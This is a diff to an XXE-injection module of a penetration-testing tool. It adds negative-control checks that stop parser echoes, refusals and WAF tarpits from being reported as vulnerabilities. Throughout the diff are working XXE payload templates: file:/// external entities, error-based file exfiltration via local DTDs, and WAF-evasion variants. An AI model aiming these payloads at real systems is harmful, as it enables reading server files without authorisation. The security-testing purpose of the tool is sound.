@@ -340,7 +340,20 @@ def _echoed(page):
     return False
 
 
+def _unreferenced(payload, reference, encoding=None):
+    """Negative control: True if SENTINEL comes back also for the same payload having the entity declared but
+    never referenced. Parser has nothing to expand/fetch then, so that response only repeats (parts of) the
+    request (e.g. echo with special characters stripped, or a refusal such as defusedxml's
+    "EntitiesForbidden(name='xxe', system_id='file:///...')")"""
+
+    body = payload.replace(reference, "")
+    return SENTINEL in getUnicode(_send(getText(body).encode(encoding) if encoding else body))
+
+
 def _report(title, payload, vulnType="XXE injection"):
+    if _MARKER:
+        payload = payload.replace(_MARKER, "")   # as in _send()
+
     if conf.beep:
         beep()
     place = conf.method or HTTPMETHOD.POST
@@ -472,7 +485,7 @@ def _tryInternal(xml, rootName, baseline, index=None):
     payload = _placeRef(_buildDoctype(xml, rootName, subset), "&%s;" % ent, attrs=True, index=index)
     page = _send(payload)
 
-    if SENTINEL in page and ("&%s;" % ent) not in page and not _echoed(page) and SENTINEL not in baseline:
+    if SENTINEL in page and ("&%s;" % ent) not in page and not _echoed(page) and SENTINEL not in baseline and not _unreferenced(payload, "&%s;" % ent):
         return payload, page
     return None, page
 
@@ -622,7 +635,7 @@ def _tryError(xml, rootName):
     subset = '<!ENTITY %% xxe SYSTEM "file:///%s/nonexistent">\n%%xxe;' % SENTINEL
     payload = _buildDoctype(xml, rootName, subset)
     page = _send(payload)
-    if SENTINEL in page and not _echoed(page):
+    if SENTINEL in page and not _echoed(page) and not _unreferenced(payload, "%xxe;"):
         return payload, page
     return None, page
 
@@ -640,7 +653,7 @@ def _tryLocalDtd(xml, rootName):
         ) % (dtdPath, entName, SENTINEL)
         payload = _buildDoctype(xml, rootName, subset)
         page = _send(payload)
-        if SENTINEL in page and not _echoed(page):
+        if SENTINEL in page and not _echoed(page) and not _unreferenced(payload, "%local_dtd;"):
             return payload, page
     return None, ""
 
@@ -691,8 +704,10 @@ def _tryErrorExfil(xml, rootName, errorChannel=False):
                      '<!ENTITY &#x25; eval "<!ENTITY &#x26;#x25; error SYSTEM &#x27;file:///%s/&#x25;file;&#x27;>">'
                      '&#x25;eval;&#x25;error;') % (systemId, marker)
             subset = '<!ENTITY %% local_dtd SYSTEM "%s">\n<!ENTITY %% %s \'%s\'>\n%%local_dtd;' % (dtdPath, entName, inner)
-            content = _extract(_send(_buildDoctype(xml, rootName, subset)), isB64)
-            if content:
+            payload = _buildDoctype(xml, rootName, subset)
+            content = _extract(_send(payload), isB64)
+            # Note: without the reference nothing is being read (i.e. page just repeats parts of the request)
+            if content and marker not in getUnicode(_send(payload.replace("%local_dtd;", ""))):
                 return content, fileName
 
     # (b) DTD we host on the exfil service - egress + verbose errors (third party):
@@ -741,7 +756,7 @@ def _tryEvasions(xml, rootName, baseline):
     subset = '<!ENTITY %s "%s">' % (ent, SENTINEL)
     body = _placeRef(_buildDoctype(xml, rootName, subset), "&%s;" % ent)
     page = _send(getText(body).encode("utf-16"))   # BOM-prefixed UTF-16, py2/py3 alike
-    if SENTINEL in page and not _echoed(page) and SENTINEL not in baseline:
+    if SENTINEL in page and not _echoed(page) and SENTINEL not in baseline and not _unreferenced(body, "&%s;" % ent, "utf-16"):
         return "In-band via UTF-16 re-encoding (WAF evasion)", getUnicode(body)
 
     # (2) PUBLIC keyword instead of SYSTEM: bypasses filters that only blocklist
@@ -749,7 +764,7 @@ def _tryEvasions(xml, rootName, baseline):
     subset = '<!ENTITY %% xxe PUBLIC "-//sqlmap//XXE//EN" "file:///%s/nonexistent">\n%%xxe;' % SENTINEL
     body = _buildDoctype(xml, rootName, subset)
     page = _send(body)
-    if SENTINEL in page and not _echoed(page):
+    if SENTINEL in page and not _echoed(page) and not _unreferenced(body, "%xxe;"):
         return "Error-based via PUBLIC keyword (WAF evasion)", body
 
     return None, None
@@ -772,7 +787,9 @@ def _tryTimeBlind(xml, rootName):
     entity aimed at a non-routable TEST-NET host stalls a fetching parser on the
     connection. Confirmed only on a large, reproducible delay measured against a
     DTD-processing control (an internal parameter entity, no fetch) - so DTD
-    overhead alone cannot trip it and only the outbound-fetch stall counts."""
+    overhead alone cannot trip it and only the outbound-fetch stall counts. The same
+    entity aimed at a closed local port (refused at once) must be fast, otherwise it
+    is something stalling on the payload itself (e.g. WAF tarpit)."""
 
     control = _buildDoctype(xml, rootName, '<!ENTITY %% c "x">\n%%c;')
     baseline = max(_timed(control, conf.timeout), _timed(control, conf.timeout))
@@ -789,6 +806,8 @@ def _tryTimeBlind(xml, rootName):
         payload = _buildDoctype(xml, rootName, subset)
 
         if _timed(payload, probeTimeout) < threshold:
+            return None
+        if _timed(payload.replace(XXE_BLACKHOLE_HOST, "127.0.0.1:1"), probeTimeout) >= threshold:
             return None
         if _timed(payload, probeTimeout) < threshold:   # must reproduce
             return None
